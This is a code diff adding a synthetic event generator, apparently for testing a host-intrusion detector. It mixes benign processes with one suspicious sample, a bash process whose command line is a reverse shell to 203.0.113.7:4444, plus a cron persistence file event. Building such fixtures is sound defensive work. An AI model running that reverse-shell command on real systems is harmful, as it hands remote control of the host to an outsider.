@@ -285,3 +285,74 @@ def generate(
         if sleep is not None and interval:
             sleep(interval)
         virtual += interval
+
+
+def host_events(seed: int | None = None, now_ms: int | None = None) -> list[dict]:
+    """A small batch of synthetic HostEvents: benign processes plus one suspicious shell."""
+    rng = random.Random(seed)
+    t = now_ms or int(time.time() * 1000)
+
+    def proc(name, exe, parent, chain, **kw):
+        pid = rng.randint(2000, 40000)
+        ev = {
+            "ts_ms": t,
+            "kind": "process",
+            "source": "poll",
+            "pid": pid,
+            "ppid": 1,
+            "start_ms": t - 5000,
+            "name": name,
+            "exe": exe,
+            "exe_deleted": False,
+            "cmdline": exe,
+            "argc": 1,
+            "uid": 1000,
+            "user": "demo",
+            "mnt_ns_host": True,
+            "parent_name": parent,
+            "parent_chain": chain,
+            "threads": 4,
+            "cpu_pct": 1.0,
+            "rss_mb": 20.0,
+            "num_fds": 8,
+            "open_files": [],
+            "connections": [],
+            "children": 0,
+        }
+        ev.update(kw)
+        return ev
+
+    return [
+        proc("sshd", "/usr/sbin/sshd", "systemd", ["systemd"]),
+        proc("python3", "/usr/bin/python3", "bash", ["bash", "sshd"]),
+        proc(
+            "bash",
+            "/tmp/.x/bash",
+            "nginx",
+            ["nginx", "systemd"],
+            exe_deleted=True,
+            cmdline="bash -i >& /dev/tcp/203.0.113.7/4444 0>&1",
+            connections=[
+                {
+                    "proto": "tcp",
+                    "laddr": "10.0.0.5",
+                    "lport": 41234,
+                    "raddr": "203.0.113.7",
+                    "rport": 4444,
+                    "status": "ESTABLISHED",
+                }
+            ],
+        ),
+        {
+            "ts_ms": t,
+            "kind": "file",
+            "path": "/etc/cron.d/updater",
+            "change": "created",
+            "category": "persistence",
+            "sha256": "0" * 64,
+            "size": 80,
+            "mode": "0o644",
+            "uid": 0,
+            "executable": False,
+        },
+    ]
